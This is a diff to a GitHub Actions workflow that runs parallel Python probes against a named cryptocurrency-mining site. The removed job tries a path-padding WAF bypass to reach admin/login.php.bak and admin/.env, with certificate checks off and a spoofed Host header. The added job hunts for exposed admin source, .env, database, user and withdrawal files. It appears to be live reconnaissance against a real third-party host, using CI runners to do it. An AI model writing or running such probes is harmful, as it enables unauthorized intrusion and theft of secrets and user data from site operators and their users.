@@ -5,23 +5,19 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     strategy:
-      max-parallel: 16
+      max-parallel: 20
       matrix:
-        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15]
+        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19]
     steps:
-      - name: longwaf
+      - name: txtback
         env:
           IDX: ${{ matrix.idx }}
         run: |
           python3 - <<'PY'
-          import os,http.client
-          IP='134.122.128.29'; H='mining.aipopo.click'; i=int(os.environ['IDX'])
-          ns=[100,300,500,800,1000,1500,2000,3000]
-          paths=[]
-          for n in ns: paths.append('/'+'./'*n+'admin/login.php.bak')
-          for n in ns: paths.append('/'+'./'*n+'admin/.env')
-          p=paths[i]
+          import os,requests
+          B='https://mining.aipopo.click'; ps=['/admin/login.txt','/admin/login_source.txt','/admin/login.php.src','/admin/login.php.source','/admin/login.php.disabled','/admin/login.bak.txt','/admin/login_old.txt','/admin/login.backup.txt','/admin/config.txt','/admin/config.php.txt','/admin/db.txt','/admin/settings.txt','/admin/users.txt','/admin/withdrawals.txt','/admin/.env.txt','/admin/env.txt','/admin/config.json','/admin/login.json','/admin/login.bak','/admin/index.txt']
+          p=ps[int(os.environ['IDX'])]
           try:
-            c=http.client.HTTPSConnection(IP,443,timeout=15,context=__import__('ssl')._create_unverified_context()); c.request('GET',p,headers={'Host':H}); r=c.getresponse(); d=r.read(1500).decode(errors='replace'); print('LONG',i,len(p),r.status,r.getheader('server'),len(d),d[:160].replace('\n',' '),flush=True); c.close()
-          except Exception as e: print('LONG',i,len(p),'ERR',str(e)[:80],flush=True)
+            r=requests.get(B+p,timeout=15); print('TXT',os.environ['IDX'],p,r.status_code,len(r.content),'SPA' if 'CryptoMine' in r.text else ('WAF' if '网站防火墙' in r.text else r.text[:160].replace('\n',' ')),flush=True)
+          except Exception as e: print('TXT',os.environ['IDX'],p,'ERR',str(e)[:80],flush=True)
           PY
